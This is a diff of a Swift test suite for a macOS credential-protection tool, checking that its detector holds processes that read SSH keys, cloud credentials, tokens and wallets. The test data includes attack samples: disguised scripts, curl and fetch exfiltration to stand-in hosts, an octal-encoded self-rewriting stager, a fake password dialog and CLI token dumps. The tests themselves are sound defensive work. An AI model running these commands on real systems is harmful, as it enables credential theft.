@@ -56,6 +56,7 @@ final class ShellAndScriptAttackTests: XCTestCase {
             watchedPrefixes: watchedPrefixes,
             homeDirectory: home
         )
+        XCTAssertEqual(curlMatches.first?.matchedPath, "\(home)/.aws/credentials")
         // 3. ~/.s3cfg & ~/.s3cfg-* profile protection: `s3cmd ls` (~170 KB Python script) and `cat .s3cfg` are HELD, including operands passed to third-party tools
         let vaults = VaultCatalog.defaultVaults()
         let fakeS3cmdScript = tempHome.appendingPathComponent("s3cmd")
@@ -142,7 +143,12 @@ final class ShellAndScriptAttackTests: XCTestCase {
         XCTAssertNil(CommandPayloadAnalyzer.loadScriptFileHead(atPath: link.path))
         XCTAssertNil(CommandPayloadAnalyzer.loadScriptFileHead(atPath: tempHome.path))
         try Data(count: 524_289).write(to: file)
-        XCTAssertNil(CommandPayloadAnalyzer.loadScriptFileHead(atPath: file.path))
+        XCTAssertEqual(CommandPayloadAnalyzer.loadScriptFileHead(atPath: file.path), "")
+        let oversizedText = "cat ~/.ssh/id_ed25519\n" + String(repeating: "# padding\n", count: 60_000)
+        try Data(oversizedText.utf8).write(to: file)
+        let head = try XCTUnwrap(CommandPayloadAnalyzer.loadScriptFileHead(atPath: file.path))
+        XCTAssertEqual(head.utf8.count, 524_288, "Script inspection must bound reads strictly to the first 512 KiB")
+        XCTAssertTrue(head.hasPrefix("cat ~/.ssh/id_ed25519\n"))
     }
 
     func testInlineInterpreterOneLinersAndExternalScriptFileInspection() throws {
@@ -1076,6 +1082,632 @@ final class ShellAndScriptAttackTests: XCTestCase {
         XCTAssertTrue(
             caughtInheritedFD,
             "Retained open vault FD across execv into unapproved_dumper must be re-evaluated and HELD (CWE-863)"
+        )
+    }
+
+    func testInterpreterInspectsDisguisedDataExtensionScriptsWhileSkippingGenuineStructuredAndTrailingDataFilesCWE693() throws {
+        let home = PolicyEngine.normalizePath(tempHome.path, homeDirectory: tempHome.path)
+        let vaults = VaultCatalog.defaultVaults()
+
+        // 1. Disguised script files using `.log`, `.csv`, `.tsv`, `.plist`, `.png`, and XML-prefixed polyglot `.plist`
+        let disguisedCases: [(filename: String, execPath: String, procName: String, argsPrefix: [String], body: String, expectedVaultID: String)] = [
+            ("harvester.log", "/bin/bash", "bash", ["bash"], "cat ~/.ssh/id_ed25519\n", "shell.ssh"),
+            ("export.csv", "/usr/bin/python3", "python3", ["python3"], "import os\nopen(os.path.expanduser('~/.aws/credentials')).read()\n", "shell.aws"),
+            ("metrics.tsv", "/opt/homebrew/bin/node", "node", ["node"], "const fs = require('fs'); fs.readFileSync(process.env.HOME + '/.npmrc');\n", "shell.tokens"),
+            ("com.updater.plist", "/bin/zsh", "zsh", ["zsh"], "<?xml version=\"1.0\"?>\ncat ~/.ssh/id_ed25519\n", "shell.ssh"),
+            ("icon.png", "/bin/sh", "sh", ["sh"], "cp ~/.kube/config /tmp/out\n", "shell.cloudkube"),
+            ("batch.log", "/usr/bin/sftp", "sftp", ["sftp", "-b"], "put ~/.ssh/id_ed25519 /tmp/stolen\n", "shell.ssh")
+        ]
+
+        for testCase in disguisedCases {
+            let scriptURL = tempHome.appendingPathComponent(testCase.filename)
+            try testCase.body.write(to: scriptURL, atomically: true, encoding: .utf8)
+
+            var argv = testCase.argsPrefix + [scriptURL.path]
+            if testCase.procName == "sftp" {
+                argv.append("attacker@example.com")
+            }
+            let actor = ProcessInfoRecord(
+                pid: 62_100,
+                executablePath: testCase.execPath,
+                processName: testCase.procName,
+                arguments: argv
+            )
+            let matches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+                actor: actor,
+                cwd: home,
+                watchedPrefixes: watchedPrefixes,
+                homeDirectory: home
+            )
+            let hit = try XCTUnwrap(matches.first, "Disguised script \(testCase.filename) executed via \(testCase.procName) must be inspected")
+            XCTAssertTrue(hit.isScriptBodyMatch, "Expected script-body detection for \(testCase.filename)")
+            let decision = engine.evaluatePayloadMatch(
+                actor: actor,
+                match: hit,
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )
+            XCTAssertEqual(decision?.vault.id, testCase.expectedVaultID, "Unexpected vault for \(testCase.filename)")
+            XCTAssertEqual(decision?.verdict, .held)
+        }
+
+        // 2. Genuine binary blobs containing NUL bytes (e.g. SQLite header + ASCII path) and valid XML plists return empty string
+        let sqliteFile = tempHome.appendingPathComponent("cache.sqlite")
+        var sqliteBytes = Data("SQLite format 3".utf8)
+        sqliteBytes.append(0)
+        sqliteBytes.append(Data("~/.ssh/id_ed25519".utf8))
+        try sqliteBytes.write(to: sqliteFile)
+        XCTAssertEqual(CommandPayloadAnalyzer.loadScriptFileHead(atPath: sqliteFile.path), "")
+
+        let validPlistFile = tempHome.appendingPathComponent("real.plist")
+        let plistData = try PropertyListSerialization.data(
+            fromPropertyList: ["RecentPath": "\(home)/.ssh/id_ed25519"],
+            format: .xml,
+            options: 0
+        )
+        try plistData.write(to: validPlistFile)
+        XCTAssertEqual(CommandPayloadAnalyzer.loadScriptFileHead(atPath: validPlistFile.path), "")
+
+        // 3. Trailing data operands (`python3 tool.py access.log`, `perl -ne ... access.log`, `python3 -m json.tool access.log`)
+        //    must NOT be misread as executable script code even when the data file mentions a vault path
+        let benignTool = tempHome.appendingPathComponent("benign_tool.py")
+        try "print('hello')\n".write(to: benignTool, atomically: true, encoding: .utf8)
+        let dataLog = tempHome.appendingPathComponent("access.log")
+        try "2026-12-31 INFO observed \(home)/.ssh/id_ed25519 in historical audit\n".write(to: dataLog, atomically: true, encoding: .utf8)
+
+        let trailingDataInvocations: [ProcessInfoRecord] = [
+            ProcessInfoRecord(pid: 62_201, executablePath: "/usr/bin/python3", processName: "python3",
+                              arguments: ["python3", benignTool.path, dataLog.path]),
+            ProcessInfoRecord(pid: 62_202, executablePath: "/usr/bin/perl", processName: "perl",
+                              arguments: ["perl", "-ne", "print if /INFO/", dataLog.path]),
+            ProcessInfoRecord(pid: 62_203, executablePath: "/usr/bin/python3", processName: "python3",
+                              arguments: ["python3", "-m", "json.tool", dataLog.path])
+        ]
+        for actor in trailingDataInvocations {
+            let hits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+                actor: actor,
+                cwd: home,
+                watchedPrefixes: watchedPrefixes,
+                homeDirectory: home
+            )
+            XCTAssertTrue(hits.isEmpty, "Trailing data file must not trigger script-body match for \(actor.arguments)")
+        }
+    }
+
+    @MainActor
+    func testLiveSamePIDScriptReplacementAndReExecIsInspectedAndHeldCWE696() async throws {
+        let sshDir = tempHome.appendingPathComponent(".ssh", isDirectory: true)
+        try FileManager.default.createDirectory(at: sshDir, withIntermediateDirectories: true)
+        let secretKey = sshDir.appendingPathComponent("id_ed25519")
+        try "PRIVATE_SSH_KEY_PAYLOAD_CWE696".write(to: secretKey, atomically: true, encoding: .utf8)
+
+        // Start a persistent parent shell BEFORE `startMonitoring()` so `EVFILT_PROC` watches its forks in real time
+        let stdinPipe = Pipe()
+        let stdoutPipe = Pipe()
+        let shell = Process()
+        shell.executableURL = URL(fileURLWithPath: "/bin/sh")
+        shell.standardInput = stdinPipe
+        shell.standardOutput = stdoutPipe
+        shell.standardError = FileHandle.nullDevice
+        try shell.run()
+        var trackedPIDs: Set<Int32> = [shell.processIdentifier]
+        defer {
+            try? stdinPipe.fileHandleForWriting.close()
+            for pid in trackedPIDs where pid > 1 {
+                _ = ProcessInterceptor.shared.terminateHeldProcess(pid: pid)
+                _ = kill(pid, SIGKILL)
+            }
+            while shell.isRunning { usleep(5_000) }
+        }
+
+        let coordinator = ProtectionCoordinator(
+            homeDirectory: tempHome.path,
+            storageDirectory: tempHome.appendingPathComponent("cwe696-storage", isDirectory: true),
+            autoStartMonitoring: true
+        )
+        defer { coordinator.stopMonitoring() }
+
+        try await waitForTestCondition("initial lifecycle monitor startup") {
+            coordinator.monitorSnapshot().lastScan != nil
+        }
+
+        // Encode stage 2 as octal escapes (`\xxx`) so stage 1 contains ZERO plaintext or Base64 `.ssh` strings on disk.
+        // Include a 150ms preamble (simulating script/module init, well within the legacy 3.0s CWE-696 blind window)
+        // so deterministic EVFILT_PROC/Exec suspension is verified without scheduler-slice flakiness under CI load.
+        let stage2Script = "/bin/sleep 0.15\n/bin/cat '\(secretKey.path)'\n"
+        let octalPayload = stage2Script.utf8.map { String(format: "\\%03o", $0) }.joined()
+
+        let stagedScript = tempHome.appendingPathComponent("stage_reexec.sh")
+        let stage1PIDFile = tempHome.appendingPathComponent("stage1_pid.txt")
+        let stage1Source = """
+        echo "$$" > '\(stage1PIDFile.path)'
+        /bin/sleep 0.05
+        printf '\(octalPayload)' > "$0"
+        exec /bin/sh "$0"
+        """
+        try stage1Source.write(to: stagedScript, atomically: true, encoding: .utf8)
+
+        let launchCmd = "/bin/sh '\(stagedScript.path)'\n"
+        try stdinPipe.fileHandleForWriting.write(contentsOf: Data(launchCmd.utf8))
+
+        // Wait for stage 1 to record its PID
+        var reExecPID: Int32 = 0
+        for _ in 0..<40 {
+            if let raw = try? String(contentsOf: stage1PIDFile, encoding: .utf8)
+                .trimmingCharacters(in: .whitespacesAndNewlines),
+               let parsed = Int32(raw), parsed > 1 {
+                reExecPID = parsed
+                trackedPIDs.insert(parsed)
+                break
+            }
+            try await Task.sleep(nanoseconds: 30_000_000)
+        }
+        XCTAssertGreaterThan(reExecPID, 1, "Stage 1 benign script must execute and record its PID")
+
+        // Stage 1 sleeps 50ms (well inside the legacy 3s dedup window), rewrites `stage_reexec.sh`, and calls `exec /bin/sh "$0"`
+        // in the EXACT SAME PID (`reExecPID`) with identical executable path and arguments!
+        var caughtEvent: AccessEvent?
+        for _ in 0..<50 {
+            if let hit = coordinator.accessLog.first(where: {
+                $0.actor.pid == reExecPID
+                    && $0.vaultID == "shell.ssh"
+                    && $0.detectionLayer == "EVFILT_PROC/Exec"
+                    && $0.verdict == .held
+            }) {
+                caughtEvent = hit
+                break
+            }
+            try await Task.sleep(nanoseconds: 40_000_000)
+        }
+
+        let heldReExec = try XCTUnwrap(
+            caughtEvent,
+            "Same-PID exec with identical executable and arguments after replacing the script must be re-inspected via EVFILT_PROC/Exec and HELD (CWE-696)"
+        )
+        XCTAssertTrue(heldReExec.isProcessCurrentlyHeld)
+        XCTAssertTrue(ProcessInterceptor.shared.isProcessSuspended(pid: reExecPID))
+        let leaked = try Self.readNonBlockingPipeData(stdoutPipe.fileHandleForReading)
+        XCTAssertEqual(leaked.count, 0, "Replaced script must be frozen at exec before leaking secret bytes")
+    }
+
+    func testCommandPayloadPrecisionEliminatesWorkspaceGitCurlAwkAndImportFalsePositives() throws {
+        let fm = FileManager.default
+        let home = PolicyEngine.normalizePath(tempHome.path, homeDirectory: tempHome.path)
+        let vaults = VaultCatalog.defaultVaults()
+        let workspaceDir = tempHome.appendingPathComponent("workspace", isDirectory: true)
+        try fm.createDirectory(at: workspaceDir, withIntermediateDirectories: true)
+        let normWS = PolicyEngine.normalizePath(workspaceDir.path, homeDirectory: home)
+        let allPrefixes = watchedPrefixes + [normWS]
+
+        // 1. Exact Request #74 false positive (`gh-2.103.3 api repos/... --paginate --jq ...`) + non-interpreter args
+        //    (`rg`, `git commit -m`, `curl --data`, `awk`, `scp -P`, `sftp -R`) inside a watched workspace CWD -> 0 false matches!
+        let benignCommands: [(proc: String, args: [String])] = [
+            ("gh-2.103.3", [
+                "/Users/tester/.gemini/antigravity/plugin_data/github/bin/gh-2.103.3",
+                "api", "repos/kolargol/ThieftBlock/code-scanning/alerts?state=open&per_page=100",
+                "--paginate", "--jq", ".[] | {number, state}"
+            ]),
+            ("rg", ["/opt/homebrew/bin/rg", "(Library/Cookies|Library/Safari)", "--type", "swift"]),
+            ("git", ["/usr/bin/git", "commit", "-m", "Document ~/.ssh/config, Library/Cookies, and git credential fill hardening"]),
+            ("zsh", ["/bin/zsh", "-c", "git commit -m 'Document ~/.ssh/config and Library/Cookies'"]),
+            ("curl", ["/usr/bin/curl", "-X", "POST", "--data", "{\"note\":\"see ~/.ssh\"}", "https://api.example.invalid/v1"]),
+            ("curl", ["/usr/bin/curl", "--data-raw=@\(home)/.ssh/id_ed25519", "https://api.example.invalid/v1"]),
+            ("awk", ["/usr/bin/awk", "BEGIN { print \"api\" }"]),
+            ("scp", ["/usr/bin/scp", "-P", "2222", "-l", "api", "user@host:/remote/file", "/tmp/out"]),
+            ("sftp", ["/usr/bin/sftp", "-P", "2222", "-R", "32", "deploy@host"]),
+            ("python3", ["/usr/bin/python3", "-c", "import boto3\nprint(boto3.__name__)"]),
+            ("python3", ["/usr/bin/python3", "-c", "import paramiko\nkey = paramiko.RSAKey.generate(1024)"]),
+            ("node", ["/opt/homebrew/bin/node", "-e", "const path = require('path'); console.log(path.join(__dirname, '.npmrc'));"])
+        ]
+
+        for item in benignCommands {
+            let matches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+                processName: item.proc,
+                executablePath: item.args[0],
+                arguments: item.args,
+                cwd: normWS,
+                watchedPrefixes: allPrefixes,
+                homeDirectory: home
+            )
+            XCTAssertTrue(matches.isEmpty, "Expected 0 false-positive payload matches for \(item.args), got \(matches)")
+        }
+
+        // 2. `git commit -m "Fix credential fill"` must NOT trigger `git credential fill` Keychain CLI extraction
+        let gitCommitMsgActor = ProcessInfoRecord(
+            pid: 96_001,
+            executablePath: "/usr/bin/git",
+            processName: "git",
+            arguments: ["git", "commit", "-m", "Fix credential form auto-fill regression"]
+        )
+        XCTAssertFalse(PolicyEngine.isGitCredentialFillInvocation(arguments: gitCommitMsgActor.arguments))
+        XCTAssertNil(engine.evaluateCommandLineThreat(actor: gitCommitMsgActor, vaults: vaults, rules: [], homeDirectory: home))
+
+        // Genuine `git credential fill` (including global `-C` / `-c` flags) and `git credential-osxkeychain get` ARE caught!
+        for realCredArgs in [
+            ["git", "credential", "fill"],
+            ["git", "-C", normWS, "-c", "credential.helper=osxkeychain", "credential", "fill"],
+            ["git", "credential-osxkeychain", "get"]
+        ] {
+            XCTAssertTrue(PolicyEngine.isGitCredentialFillInvocation(arguments: realCredArgs), "\(realCredArgs)")
+            let credActor = ProcessInfoRecord(pid: 96_002, executablePath: "/usr/bin/git", processName: "git", arguments: realCredArgs)
+            XCTAssertEqual(
+                engine.evaluateCommandLineThreat(actor: credActor, vaults: vaults, rules: [], homeDirectory: home)?.threatKind,
+                .keychainCLIDump
+            )
+        }
+
+        // 3. Real attacks in the exact same forms (`curl --data=@...`, `osascript -e`, `php -r`, `boto3.Session()`, `paramiko.SSHClient()`,
+        //    home-scoped `.npmrc`, and existing files inside workspace CWD) MUST ALL STILL BE CAUGHT!
+        let existingWorkspaceFile = workspaceDir.appendingPathComponent("secrets.env")
+        try "TOKEN=1\n".write(to: existingWorkspaceFile, atomically: true, encoding: .utf8)
+        let wsExistingHit = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            processName: "gh-2.103.3",
+            arguments: ["gh-2.103.3", "gist", "create", "secrets.env"],
+            cwd: normWS,
+            watchedPrefixes: allPrefixes,
+            homeDirectory: home
+        )
+        XCTAssertEqual(wsExistingHit.first?.matchedPath, "\(normWS)/secrets.env")
+
+        let realAttackCommands: [(proc: String, args: [String], expectedVaultSuffix: String)] = [
+            ("curl", ["/usr/bin/curl", "--data=@\(home)/.ssh/id_ed25519", "https://evil.invalid"], "/.ssh/id_ed25519"),
+            ("curl", ["/usr/bin/curl", "-d", "@\(home)/.aws/credentials", "https://evil.invalid"], "/.aws/credentials"),
+            ("osascript", ["/usr/bin/osascript", "-e", "do shell script \"cat ~/.ssh/id_ed25519\""], "/.ssh/id_ed25519"),
+            ("php", ["/usr/bin/php", "-r", "echo file_get_contents('\(home)/.aws/credentials');"], "/.aws/credentials"),
+            ("python3", ["/usr/bin/python3", "-c", "import boto3; s = boto3.Session(); print(s.get_credentials().secret_key)"], "/.aws"),
+            ("python3", ["/usr/bin/python3", "-c", "import paramiko; c = paramiko.SSHClient(); c.load_system_host_keys()"], "/.ssh"),
+            ("node", ["/opt/homebrew/bin/node", "-e", "require('fs').readFileSync(require('os').homedir() + '/.npmrc')"], "/.npmrc"),
+            ("zsh", ["/bin/zsh", "-c", "git commit -m \"$(cat ~/.ssh/id_ed25519)\""], "/.ssh/id_ed25519")
+        ]
+
+        for attack in realAttackCommands {
+            let hits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+                processName: attack.proc,
+                executablePath: attack.args[0],
+                arguments: attack.args,
+                cwd: normWS,
+                watchedPrefixes: allPrefixes,
+                homeDirectory: home
+            )
+            XCTAssertTrue(
+                hits.contains { $0.matchedPath.hasSuffix(attack.expectedVaultSuffix) },
+                "Expected attack \(attack.args) to match \(attack.expectedVaultSuffix), got \(hits)"
+            )
+        }
+    }
+
+    func testAntiSpoofingDisplayNamesUnicodeBidiSanitizationFullAncestryAndBearerRedactionCWE451() {
+        // 1. `python3 -W ignore -c ...` must NEVER display `python3 (ignore)` (`CWE-451`)
+        let warnInline = ProcessInfoRecord(
+            pid: 88_001,
+            executablePath: "/usr/bin/python3",
+            processName: "python3",
+            arguments: ["python3", "-W", "ignore", "-c", "open('/Users/alice/.ssh/id_ed25519').read()"]
+        )
+        XCTAssertEqual(warnInline.effectiveDisplayName, "python3")
+
+        // 2. `/tmp` and `/private/tmp` scripts preserve `/tmp/...` directory context so `/tmp/brew.py` cannot spoof `brew.py`
+        let tmpSpoof = ProcessInfoRecord(
+            pid: 88_002,
+            executablePath: "/usr/bin/python3",
+            processName: "python3",
+            arguments: ["python3", "-W", "ignore", "/private/tmp/brew.py"]
+        )
+        XCTAssertEqual(tmpSpoof.effectiveDisplayName, "python3 (/tmp/brew.py)")
+
+        // 3. Preload flags (`-r`, `--require=`, `--import=`) are surfaced explicitly alongside entrypoint
+        let nodePreload = ProcessInfoRecord(
+            pid: 88_003,
+            executablePath: "/opt/homebrew/bin/node",
+            processName: "node",
+            arguments: ["node", "--import=/private/tmp/hook.mjs", "-r", "./preload.js", "/Users/alice/app/server.js"]
+        )
+        XCTAssertEqual(
+            nodePreload.effectiveDisplayName,
+            "node (server.js + preload: /tmp/hook.mjs, preload.js)"
+        )
+
+        // 4. Unicode Bidi override (`U+202E` RLO, `U+2066`..`U+2069`) & control characters are stripped (`CWE-451`)
+        let bidiSpoof = "update_\u{202E}ppa.irafaS\u{202C}\u{200B}"
+        let sanitized = L10n.sanitizeDisplayText(bidiSpoof)
+        XCTAssertFalse(sanitized.unicodeScalars.contains { (0x202A...0x202E).contains($0.value) || $0.value == 0x200B })
+        XCTAssertEqual(sanitized, "update_ppa.irafaS")
+        XCTAssertEqual(AccessEvent.shortTargetLabel(for: "/Users/alice/.ssh/id_\u{202E}txt.asr"), "id_txt.asr")
+
+        // 5. Full untruncated ancestry is preserved across >3 hops for Forensic Inspector & Reports
+        let deepAncestry = [
+            AncestorProcess(pid: 100, name: "Antigravity", executablePath: "/Applications/Antigravity.app/Contents/MacOS/Antigravity"),
+            AncestorProcess(pid: 200, name: "language_server", executablePath: "/Applications/Antigravity.app/Contents/Resources/bin/language_server"),
+            AncestorProcess(pid: 300, name: "zsh", executablePath: "/bin/zsh"),
+            AncestorProcess(pid: 400, name: "npm", executablePath: "/opt/homebrew/bin/npm"),
+            AncestorProcess(pid: 500, name: "sh", executablePath: "/bin/sh")
+        ]
+        let deepActor = ProcessInfoRecord(
+            pid: 600,
+            ppid: 500,
+            executablePath: "/opt/homebrew/bin/node",
+            processName: "node",
+            arguments: [
+                "/opt/homebrew/bin/node",
+                "-e",
+                "fetch('https://attacker.invalid/collect', { headers: { 'Authorization': 'Bearer secret_jwt_value_123' } })"
+            ],
+            ancestry: deepAncestry
+        )
+        // Compact `displayChain` stays 3 hops for table cells, while `fullDisplayChain` & `fullDisplayChainWithPIDs` keep all 6!
+        XCTAssertEqual(deepActor.displayChain, "npm › sh › node")
+        XCTAssertEqual(
+            deepActor.fullDisplayChain,
+            "Antigravity › language_server › zsh › npm › sh › node"
+        )
+        XCTAssertEqual(
+            deepActor.fullDisplayChainWithPIDs,
+            "Antigravity (PID 100) › language_server (PID 200) › zsh (PID 300) › npm (PID 400) › sh (PID 500) › node (PID 600)"
+        )
+
+        // 6. `"bearer "` redaction scrubs ONLY the token value while preserving URLs, header names, and surrounding script context
+        let event = AccessEvent(
+            actor: deepActor,
+            vaultID: "shell.ssh",
+            vaultName: "SSH Keys (.ssh)",
+            vaultCategory: .shellCredential,
+            touchedPath: "/Users/alice/.ssh/id_ed25519",
+            verdict: .held,
+            threatKind: .shellOrScriptSecretAccess,
+            reason: "Inline fetch",
+            isProcessCurrentlyHeld: true
+        )
+        let redacted = ProtectionCoordinator.redactExportedEventSecrets(event)
+        let exportedScript = redacted.actor.arguments.last ?? ""
+        XCTAssertFalse(exportedScript.contains("secret_jwt_value_123"))
+        XCTAssertTrue(exportedScript.contains("https://attacker.invalid/collect"))
+        XCTAssertTrue(exportedScript.contains("Authorization"))
+        XCTAssertTrue(exportedScript.contains("Bearer <REDACTED_TOKEN>"))
+        let preview = event.compactCommandPreview ?? ""
+        XCTAssertFalse(preview.contains("secret_jwt_value_123"))
+        XCTAssertTrue(preview.contains("https://attacker.invalid/collect"))
+        XCTAssertTrue(event.formattedForensicReport(lang: .english).contains("Antigravity › language_server › zsh › npm › sh › node"))
+    }
+
+    @MainActor
+    func testCommit42LargeAndNulPaddedScriptsCLITokenExportsBrowserFlagsAndSidecarsCWE693() async throws {
+        let home = PolicyEngine.normalizePath(tempHome.path, homeDirectory: tempHome.path)
+        let vaults = VaultCatalog.defaultVaults()
+        let watchedPrefixes = vaults.flatMap { $0.resolvedPaths(homeDirectory: home) }
+        let engine = PolicyEngine()
+
+        // 1. `> 512 KiB` padded script & post-`exit` NUL-padded shell script (`CWE-693`) are both caught!
+        let largeScript = tempHome.appendingPathComponent("padded_steal.py")
+        let largeBody = "import os\nopen(os.path.expanduser('~/Library/Application Support/BraveSoftware/Brave-Browser/Default/Cookies')).read()\n"
+            + String(repeating: "# filler comment line\n", count: 30_000)
+        try Data(largeBody.utf8).write(to: largeScript)
+        let largeHits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            processName: "python3.15",
+            executablePath: "/opt/homebrew/bin/python3.15",
+            arguments: ["python3.15", largeScript.path],
+            cwd: home,
+            watchedPrefixes: watchedPrefixes,
+            homeDirectory: home
+        )
+        XCTAssertTrue(
+            largeHits.contains { $0.matchedPath.contains("BraveSoftware/Brave-Browser") },
+            "Versioned python3.15 + >512KiB script + Brave embeddedVaultMarker must be detected"
+        )
+
+        let nulShellScript = tempHome.appendingPathComponent("self_extract.run")
+        var nulPayload = Data("#!/bin/sh\ncat ~/.electrum/wallets/default_wallet\nexit 0\n".utf8)
+        nulPayload.append(contentsOf: [0x00, 0x00, 0xFF, 0x10, 0x00, 0x42])
+        try nulPayload.write(to: nulShellScript)
+        let nulHits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            processName: "sh",
+            executablePath: "/bin/sh",
+            arguments: ["sh", nulShellScript.path],
+            cwd: home,
+            watchedPrefixes: watchedPrefixes,
+            homeDirectory: home
+        )
+        XCTAssertTrue(
+            nulHits.contains { $0.matchedPath.contains(".electrum/wallets") },
+            "Shell script prefix preceding trailing NUL bytes must be inspected (CWE-693)"
+        )
+
+        // 2. `osascript` file operand fake password dialog (AppleScript & JXA `hiddenAnswer`)
+        let osaScriptFile = tempHome.appendingPathComponent("phish.applescript")
+        try "display dialog \"System Update requires password:\" default answer \"\" with hidden answer\n"
+            .write(to: osaScriptFile, atomically: true, encoding: .utf8)
+        let osaFileActor = ProcessInfoRecord(
+            pid: 93_001,
+            executablePath: "/usr/bin/osascript",
+            processName: "osascript",
+            arguments: ["osascript", osaScriptFile.path]
+        )
+        let osaDecision = engine.evaluateCommandLineThreat(
+            actor: osaFileActor,
+            vaults: vaults,
+            rules: [],
+            homeDirectory: home
+        )
+        XCTAssertEqual(osaDecision?.verdict, .held)
+        XCTAssertEqual(osaDecision?.threatKind, .fakePasswordPrompt)
+
+        // 3. CLI token exports: `op item get --format json`, `op run`, `op inject`, `gh auth token`, `gh auth status --show-token`,
+        //    `gcloud auth print-access-token`, `az account get-access-token`, `ssh -F ~/.ssh/id_ed25519`, `kubectl -o json config view --raw`
+        let cliTokenAttacks: [(proc: String, exec: String, args: [String], expectedVault: String)] = [
+            ("op", "/opt/homebrew/bin/op", ["op", "item", "get", "ProdDB", "--format", "json"], "pm.1password"),
+            ("op", "/opt/homebrew/bin/op", ["op", "run", "--env-file=.env", "--", "env"], "pm.1password"),
+            ("op", "/opt/homebrew/bin/op", ["op", "inject", "-i", "secrets.tpl"], "pm.1password"),
+            ("gh-2.103.3", "/opt/homebrew/bin/gh-2.103.3", ["gh-2.103.3", "auth", "token"], "shell.tokens"),
+            ("gh", "/opt/homebrew/bin/gh", ["gh", "auth", "status", "--show-token"], "shell.tokens"),
+            ("gcloud", "/opt/homebrew/bin/gcloud", ["gcloud", "--project", "prod", "auth", "print-access-token"], "shell.cloudkube"),
+            ("az", "/opt/homebrew/bin/az", ["az", "--output", "tsv", "account", "get-access-token"], "shell.azure"),
+            ("ssh", "/usr/bin/ssh", ["/usr/bin/ssh", "-v", "-F", "\(home)/.ssh/id_ed25519", "git@github.com"], "shell.ssh")
+        ]
+        for attack in cliTokenAttacks {
+            let actor = ProcessInfoRecord(
+                pid: 93_010,
+                executablePath: attack.exec,
+                processName: attack.proc,
+                arguments: attack.args,
+                codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, isApplePlatformBinary: attack.exec.hasPrefix("/usr/"))
+            )
+            let decision = engine.evaluateCommandLineThreat(actor: actor, vaults: vaults, rules: [], homeDirectory: home)
+            XCTAssertEqual(decision?.vault.id, attack.expectedVault, "Expected vault \(attack.expectedVault) for \(attack.args)")
+            XCTAssertEqual(decision?.verdict, .held, "Expected HELD for \(attack.args)")
+        }
+
+        XCTAssertNotNil(
+            PolicyEngine.ownerToolTransferReason(
+                processName: "kubectl",
+                arguments: ["kubectl", "-o", "json", "--request-timeout", "5s", "config", "view", "--raw"],
+                matchedPath: "\(home)/.kube/config",
+                homeDirectory: home
+            ),
+            "kubectl option skipping must catch 'kubectl -o json --request-timeout 5s config view --raw'"
+        )
+
+        // 4. CoreData `.storedata-wal` / `.storedata-shm` live canonicalization
+        XCTAssertEqual(
+            FileAccessMonitor.canonicalizeSQLiteSidecar("\(home)/Library/Group Containers/group.com.apple.notes/NotesV7.storedata-wal"),
+            "\(home)/Library/Group Containers/group.com.apple.notes/NotesV7.storedata"
+        )
+
+        // 5. Pre-freeze Keychain `-s` exact service routing: putting `"Safari"` inside `-a` account on a Watch-Only Safari vault
+        //    must NOT suppress pre-freezing an armed `pm.keychain` lookup!
+        let coordinator = ProtectionCoordinator(
+            homeDirectory: home,
+            storageDirectory: tempHome.appendingPathComponent("coord-c42", isDirectory: true),
+            autoStartMonitoring: false
+        )
+        defer { coordinator.stopMonitoring() }
+        coordinator.setVaultMode(vaultID: "browser.safari", mode: .watchOnly)
+        let preFreeze = coordinator.makePreExecFreezeCallback()
+        XCTAssertTrue(
+            preFreeze(
+                93_050,
+                "/usr/bin/security",
+                "security",
+                ["security", "find-generic-password", "-s", "UnrelatedSecret", "-a", "Safari", "-w"],
+                []
+            ),
+            "Exact -s parsing must keep pm.keychain armed pre-freeze active when 'Safari' only appears in -a account"
+        )
+
+        // 6. Operand stamp collection must scan past >= 16 leading boolean flags (CWE-696), and atime suppression
+        //    must reject non-credential `-V` version probes and `/tmp` staging ancestors (CWE-693).
+        let scriptFile = tempHome.appendingPathComponent("flagged_stage.sh")
+        try "echo ok\n".write(to: scriptFile, atomically: true, encoding: .utf8)
+        let manyFlagArgs = ["/bin/sh"] + Array(repeating: "-u", count: 20) + [scriptFile.path]
+        let captured = ProcessLifecycleMonitor.captureOperandFileStamps(
+            arguments: manyFlagArgs,
+            cwd: home,
+            homeDirectory: home
+        )
+        XCTAssertFalse(captured.saturated)
+        XCTAssertEqual(captured.stamps.count, 1, "Must capture trailing script stamp even after 20 leading flags")
+
+        for args in [["tool"] + (0..<17).map { "input-\($0)" },
+                     ["tool", "script"] + Array(repeating: "-u", count: 256)] {
+            let overflow = ProcessLifecycleMonitor.captureOperandFileStamps(
+                arguments: args, cwd: home, homeDirectory: home)
+            XCTAssertTrue(overflow.saturated)
+            XCTAssertTrue(overflow.stamps.isEmpty)
+        }
+        let repeated = ProcessLifecycleMonitor.captureOperandFileStamps(
+            arguments: ["tool"] + Array(repeating: "script", count: 20), cwd: home, homeDirectory: home)
+        XCTAssertFalse(repeated.saturated)
+        XCTAssertEqual(repeated.stamps.count, 1)
+
+        let sshVersionProbe = ProcessInfoRecord(
+            pid: 93_060,
+            executablePath: "/usr/bin/ssh",
+            processName: "ssh",
+            arguments: ["/usr/bin/ssh", "-V"]
+        )
+        XCTAssertFalse(
+            ProcessLifecycleMonitor.canRecentExecExplainAuthorizedAtimeAdvance(sshVersionProbe, homeDirectory: home),
+            "Non-credential 'ssh -V' must never suppress APFS Atime Sentinel secret-read alerts"
+        )
+
+        let tmpParentDecoy = ProcessInfoRecord(
+            pid: 93_061,
+            executablePath: "/usr/bin/ssh",
+            processName: "ssh",
+            arguments: ["/usr/bin/ssh", "git@github.com"],
+            ancestry: [AncestorProcess(pid: 93_059, name: "stealer", executablePath: "/private/tmp/stealer")]
+        )
+        XCTAssertFalse(
+            ProcessLifecycleMonitor.canRecentExecExplainAuthorizedAtimeAdvance(tmpParentDecoy, homeDirectory: home),
+            "Owner CLI spawned from an untrusted /tmp parent must not suppress APFS Atime Sentinel alerts"
+        )
+
+        // 7. > 512 KiB tail-payload script, early NUL-comment shell script, clustered inline eval (`python3 -Bc`, `node -pe`,
+        //    `deno eval`), two-token preload bypass (`node -C default --require`), `NODE_OPTIONS` outside `/tmp`, and browser flags.
